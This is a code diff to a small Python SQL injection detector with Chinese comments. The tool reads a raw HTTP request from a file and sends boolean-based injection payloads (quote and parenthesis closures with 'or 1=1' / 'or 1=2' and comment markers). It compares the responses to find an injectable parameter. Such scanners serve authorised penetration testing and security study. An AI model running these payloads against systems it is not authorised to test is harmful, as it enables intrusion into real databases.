@@ -1,34 +1,41 @@
 """"SQL注入功能实现"""
+import sys
 from difflib import SequenceMatcher
-
-from input_processing import input_process
+from SQL.input_processing import input_process
 
 CLOSURES = ["", "'", '"', ")", "')", '")', "'))", "%'"]
 COMMENTS = ["-- ", "#"]
 
 def SQL_closed_check():
-    request_full = input("请输入完整请求（注入点用awa占位）:")
+    _code = input("[+] 请把完整请求写入request.txt文件，注入点用awa占位(已完成输入y继续):")
+    if _code == "y":
+        with open("request.txt", encoding="utf-8") as f:
+            request_full = f.read()
+    else:
+        print("[-] 已退出程序")
+        return False
 
     #基准页
     base = send(request_full, "1")
     if base is None:
-        print("基准请求失败，请检查格式")
+        print("[-] 基准请求失败，请检查格式")
         return False
 
     #确保页面反复请求可复现
     if not same_page(base, send(request_full, "1")):
-        print("页面不稳定，无法判定")
+        print("[-] 页面不稳定，无法判定")
         return False
 
     #闭合尝试
     for c in CLOSURES:
         for cm in COMMENTS:
-            r_t = send(request_full, f"1{c} and 1=1 {cm}")
-            r_f = send(request_full, f"1{c} and 1=2 {cm}")
+            r_t = send(request_full, f"1{c} or 1=1 {cm}")
+            r_f = send(request_full, f"1{c} or 1=2 {cm}")
             if r_t is None or r_f is None:
                 continue
 
-            if same_page(r_t, base) and not same_page(r_f, base):
+            #恒假≈基准页，恒真≠基准页 → 条件被数据库执行 → 存在注入
+            if same_page(r_f, base) and not same_page(r_t, base):
                 print(f"[+] 存在SQL注入,闭合为{c},注释符为{cm}")
                 return True
 
@@ -40,7 +47,7 @@ def send(request_full, sql):
     try:
         return input_process(request_full, sql)
     except Exception as e:
-        print(f"请求异常:{e}")
+        print(f"[-] 请求异常:{e}")
         return None
 
 def same_page(a,b):
@@ -50,6 +57,6 @@ def same_page(a,b):
     if a.status_code != b.status_code:
         return False
     la, lb = len(a.text), len(b.text)
-    if abs(la - lb) > max(20, la * 0.02):
+    if abs(la - lb) > 20:
         return False
     return SequenceMatcher(None, a.text, b.text).ratio() > 0.98
